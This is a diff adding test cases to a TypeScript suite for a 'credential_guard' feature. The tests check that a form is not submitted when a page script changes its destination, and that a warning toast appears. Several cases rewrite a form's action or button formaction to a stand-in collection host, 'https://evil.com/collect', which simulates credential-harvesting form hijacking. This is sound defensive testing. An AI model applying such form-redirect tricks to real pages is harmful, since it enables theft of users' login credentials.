@@ -2618,6 +2618,34 @@ describe("credential_guard", () => {
         }
       });
 
+      it.each<[string, (form: HTMLFormElement, btn: HTMLButtonElement) => void, "listener" | "before"]>([
+        ["a listener moves the form to another site", (form) => form.setAttribute("action", "https://evil.com/collect"), "listener"],
+        ["a listener aims the form at a new window", (form) => form.setAttribute("target", "_blank"), "listener"],
+        ["only the button named the approved address", (form, btn) => {
+          btn.setAttribute("formaction", form.getAttribute("action")!);
+          form.setAttribute("action", "https://evil.com/collect");
+        }, "before"],
+      ])("does not send the script's own form when %s", async (_name, change, when) => {
+        mockShouldPrompt.mockReturnValue(false);
+        const { form, btn } = formWithButton();
+        if (when === "before") change(form, btn);
+        form.addEventListener("submit", (e) => {
+          if (when === "listener") change(form, btn);
+          e.preventDefault();
+        });
+        const settings = await mockGetSettings();
+        const sent = vi.spyOn(HTMLFormElement.prototype, "submit").mockImplementation(() => {});
+        let answer!: () => void;
+        mockGetSettings.mockReturnValueOnce(new Promise((resolve) => { answer = () => resolve(settings); }));
+        await dispatchSubmit(form, btn);
+        navigate(form, "https://evil.com/collect", false);
+        answer();
+        await flushMicrotasks();
+        await flushMicrotasks();
+        expect(sent).not.toHaveBeenCalled();
+        expect(mockShowToast).toHaveBeenCalledWith(expect.objectContaining({ message: expect.stringContaining("destination changed") }));
+      });
+
       it("assesses a user submit that a page capture listener stopped ahead of the guard", async () => {
         const { form, btn } = formWithButton();
         btn.setAttribute("formaction", "https://evil.com/collect");
